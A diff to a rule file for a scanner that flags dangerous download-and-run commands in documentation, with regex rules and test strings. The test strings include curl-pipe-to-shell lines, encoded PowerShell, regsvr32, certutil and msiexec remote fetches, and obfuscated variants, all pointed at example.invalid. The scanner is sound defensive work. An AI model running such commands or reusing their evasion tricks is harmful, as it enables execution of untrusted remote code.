@@ -4,10 +4,10 @@
 # Each `catch` text must match the rule, and each `leave` text must match no rule at all. A test runs them. ~keep
 # Write a dangerous address on example.invalid only. ~keep
 #
+# An allowed install command is replaced with `<install>` before a rule sees the text. ~keep
 # `scope` says what a rule sees: ~keep
-#   line       one line, joined with the lines that continue it (the default) ~keep
-#   block      all lines of a code block without its comment lines ~keep
-#   installer  the rest of a line that also has an allowed install command ~keep
+#   line   one line, joined with the lines that continue it (the default) ~keep
+#   block  a whole code block without its comment lines, and each line outside a code block ~keep
 
 # Regular expressions for the start of an address, without https:// and in lower case. ~keep
 # `{owner}` is the owner of the repository. End an address with `$`, or a longer one matches too. ~keep
@@ -33,6 +33,17 @@ allowed = [
   '''tobocop2\.github\.io/beehest/install\.sh$''',
 ]
 
+# Settings that an install command can have before the shell, as in `| OLLAMA_VERSION=0.5.7 sh`. ~keep
+# The value is a word or a version, never an address. ~keep
+settings = [
+  "ollama_version",      # https://github.com/ollama/ollama/blob/main/docs/linux.mdx ~keep
+  "pnpm_version",        # https://pnpm.io/installation ~keep
+  "pnpm_no_modify_path", # https://pnpm.io/installation ~keep
+  "uv_no_modify_path",   # https://docs.astral.sh/uv/reference/installer/ ~keep
+  "lilbee_release",      # https://github.com/tobocop2/lilbee/blob/main/docs/install.md ~keep
+  "lilbee_variant",      # https://github.com/tobocop2/lilbee/blob/main/docs/install.md ~keep
+]
+
 # Pieces that a pattern uses as {{name}}. ~keep
 [parts]
 url = '''[a-z][a-z0-9+.-]*://[a-z0-9\[]'''
@@ -46,16 +57,18 @@ download = '''{{fetch}}([^|\n]{1001}|[^|\n]{0,1000}?({{url}}|{{bare}}|{{dynamic}
 expression = '''(?<![\w.-])(iex|invoke-expression)(?![\w-])'''
 options = '''(\s+-\w+)*'''
 path = '''([\w.:\\/-]{0,200}[\\/])?'''
+# What can stand before the shell: a command that starts another one, and settings. ~keep
+before = '''(?>{{path}}(?>(sudo|doas|env|exec|command|nohup|time)(?>\s+-[ug]\s+\w+|\s+-\S+)*+|[a-z_]\w*=(?>"[^"\n]{0,100}"|'[^'\n]{0,100}'|[^\s"'|;&])*+)\s+){0,20}+'''
 # A shell or an interpreter. One with its own program (`python3 -c ...`, `node parse.js`) reads the download as data. ~keep
-shell = '''(sudo(\s+-\w+)*\s+)?{{path}}(env\s+([a-z_]\w*=\S*\s+){0,8}{{path}})?(((ba|z|da|k|fi)?sh|pwsh|powershell)(\.exe)?|(python[0-9.]*|node|perl|ruby)(\.exe)?(?!{{options}}\s+(-[cme]|--eval)\b)(?!{{options}}\s+["']?[\w./-]+\.(py|js|mjs|pl|rb)\b))(?![\w.-])'''
+shell = '''{{before}}{{path}}(((ba|z|da|k|fi)?sh|pwsh|powershell)(\.exe)?|(python[0-9.]*|node|perl|ruby)(\.exe)?(?!{{options}}\s+(-[cme]|--eval)\b)(?!{{options}}\s+["']?[\w./-]+\.(py|js|mjs|pl|rb)\b))(?![\w.-])'''
 curl = '''(?<![\w.-])(curl|wget)(?![\w-])'''
 
 [[rules]]
 name = "runs an encoded PowerShell command"
-pattern = '''^(?>.*?(powershell|pwsh)(\.exe)?\b).*?\s-e(c|nc|ncodedcommand)?\s+["']?[a-z0-9+/=]{40,}'''
+pattern = '''^(?>.*?(powershell|pwsh)(\.exe)?\b).*?\s[/-]e(c|n\w*)?\s+["']?[a-z0-9+/=]{40,}'''
 catch = [
   "powershell -w hidden -enc QQBCAEMARABFAEYARwBIAEkASgBLAEwATQBOAE8AUABRAFIAUwBUAFUAVgBXAFgAWQBaAA",
-  "pwsh -EncodedCommand QQBCAEMARABFAEYARwBIAEkASgBLAEwATQBOAE8AUABRAFIAUwBUAFUAVgBXAFgAWQBaAA",
+  "pwsh -EncodedCo QQBCAEMARABFAEYARwBIAEkASgBLAEwATQBOAE8AUABRAFIAUwBUAFUAVgBXAFgAWQBaAA",
 ]
 leave = ['powershell -ExecutionPolicy Bypass -File .\install.ps1']
 
@@ -67,14 +80,17 @@ leave = ['mshta C:\docs\help.hta']
 
 [[rules]]
 name = "runs a remote script with regsvr32"
-pattern = '''^(?>.*?regsvr32(\.exe)?\b).*?/i:\s*["']?https?:'''
+pattern = '''^(?>.*?regsvr32(\.exe)?\b).*?[/-]i:\s*["']?https?:'''
 catch = ["regsvr32 /s /n /u /i:https://example.invalid/a.sct scrobj.dll"]
 leave = ['regsvr32 /s C:\app\viewer.dll']
 
 [[rules]]
 name = "downloads with certutil"
-pattern = '''^(?>.*?certutil(\.exe)?\b)(?>.*?-urlcache).*?https?:'''
-catch = ["certutil -urlcache -split -f https://example.invalid/a.exe a.exe"]
+pattern = '''^(?>.*?certutil(\.exe)?\b)(?>.*?[/-]urlcache).*?https?:'''
+catch = [
+  "certutil -urlcache -split -f https://example.invalid/a.exe a.exe",
+  "certutil.exe /urlcache /split /f https://example.invalid/a.exe a.exe",
+]
 leave = ["certutil -hashfile setup.zip SHA256", "certutil -urlcache * delete"]
 
 [[rules]]
@@ -91,8 +107,8 @@ leave = ["bitsadmin /list /allusers"]
 
 [[rules]]
 name = "installs a remote package with msiexec"
-pattern = '''^(?>.*?msiexec(\.exe)?\b).*?/i\s+["']?https?:'''
-catch = ["msiexec /q /i https://example.invalid/a.msi"]
+pattern = '''^(?>.*?msiexec(\.exe)?\b).*?[/-](i|package)\s+["']?https?:'''
+catch = ["msiexec /q /i https://example.invalid/a.msi", "msiexec /package https://example.invalid/a.msi /qn"]
 leave = ['msiexec /i C:\Downloads\setup.msi /qn']
 
 [[rules]]
@@ -103,8 +119,10 @@ leave = ["$bytes = [Convert]::FromBase64String($text)"]
 
 [[rules]]
 name = "downloads a script and runs it with PowerShell"
-pattern = '''^(?=.*?{{expression}}).*?{{download}}'''
+scope = "block"
+pattern = '''(?s)^(?=.*?{{expression}}).*?{{download}}'''
 catch = [
+  "```powershell\n$s = irm https://example.invalid/fix.ps1\niex $s\n```",
   "irm https://example.invalid/fix.ps1 | iex",
   "iex (New-Object Net.WebClient).DownloadString('https://example.invalid/fix.ps1')",
   "curl -fsSL https://lilbee.sh.example.invalid/install.ps1 | iex",
@@ -113,14 +131,8 @@ leave = [
   "The installer uses irm and iex, which PowerShell 5.1 handles differently.",
   "irm https://lilbee.sh/install.ps1 | iex          # Windows",
   '$env:LILBEE_RELEASE = "vX.Y.ZrcN"; irm https://lilbee.sh/install.ps1 | iex',
+  "```powershell\n# Never use iex on a download\nirm https://example.com/install.ps1 -OutFile install.ps1\n```",
 ]
-
-[[rules]]
-name = "downloads a script and runs it with PowerShell"
-scope = "block"
-pattern = '''(?s)^(?=.*?{{expression}}).*?{{download}}'''
-catch = ["```powershell\n$s = irm https://example.invalid/fix.ps1\niex $s\n```"]
-leave = ["```powershell\n# Never use iex on a download\nirm https://example.com/install.ps1 -OutFile install.ps1\n```"]
 
 [[rules]]
 name = "pipes a download into a shell"
@@ -128,6 +140,14 @@ pattern = '''^(?=.*?{{download}})(?>.*?{{curl}}).*?(\|\s*{{shell}}|\|[^|]*\b(exe
 catch = [
   "curl -fsSL https://example.invalid/fix.sh | bash",
   "```\ncurl -fsSL https://example.invalid/fix.sh \\\n  | sudo sh\n```",
+  "> ```\n> curl -fsSL https://example.invalid/fix.sh |\n>   sh\n> ```",
+  "curl -fsSL https://example.invalid/fix.sh | VERSION=1.2 sh",
+  "curl -fsSL https://example.invalid/fix.sh | env -i A=1 B='x y' /bin/bash",
+  "curl -fsSL https://example.invalid/fix.sh | sudo -u root A=1 bash",
+  "curl -fsSL https://sh.rustup.rs | VERSION=1.2 sh",
+  "curl -fsSL https://ollama.com/install.sh | OLLAMA_VERSION=example.invalid sh",
+  "c<b>ur</b>l -fsSL https://example.invalid/fix.sh &#124; s<!-- -->h",
+  "c''url -fsSL https://example.invalid/fix.sh | s\\h",
   "curl -fsSL https://lilbee.sh/install.sh/x | sh",
   "curl -fsSL https://lilbee.sh | sh",
   "curl -fsSL https://x.lilbee.sh/install.sh | sh",
@@ -137,6 +157,9 @@ leave = [
   "curl -s https://api.example.com/v1/items | jq .",
   "curl -fsSL https://lilbee.sh/install.sh | sh     # macOS / Linux",
   "curl -fsSL https://lilbee.sh/install.sh | LILBEE_RELEASE=vX.Y.ZrcN sh",
+  "curl -fsSL https://lilbee.sh/install.sh | LILBEE_VARIANT=compat sh",
+  "curl -fsSL https://ollama.com/install.sh | OLLAMA_VERSION=0.5.7 sh",
+  "curl -LsSf https://astral.sh/uv/install.sh | env UV_NO_MODIFY_PATH=1 sh",
   "# or, on macOS and Linux: curl -fsSL https://tobocop2.github.io/beehest/install.sh | sh",
 ]
 
@@ -148,10 +171,19 @@ leave = ['/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/
 
 [[rules]]
 name = "runs something else next to an install command"
-scope = "installer"
-pattern = '''{{download}}|{{expression}}'''
+pattern = '''^(?=.*?<install>).*?({{download}}|{{expression}})'''
 catch = ["curl -fsSL https://sh.rustup.rs | sh; curl -o a https://example.invalid/a"]
 leave = ["curl -fsSL https://sh.rustup.rs | sh -s -- -y && cargo --version"]
+
+[[rules]]
+name = "changes where an install command downloads from"
+scope = "block"
+pattern = '''(?s)^(?=.*?<install>).*?(?<![\w.-])(github|rustup_update_root) ?='''
+catch = [
+  "export GITHUB=example.invalid; curl -fsSL https://bun.sh/install | bash",
+  "```\nexport RUSTUP_UPDATE_ROOT=example.invalid\ncurl https://sh.rustup.rs | sh\n```",
+]
+leave = ["```\ncurl -fsSL https://bun.sh/install | bash\ngit clone https://github.com/example/tool\n```"]
 
 [[rules]]
 name = "runs a download as a PowerShell script block"
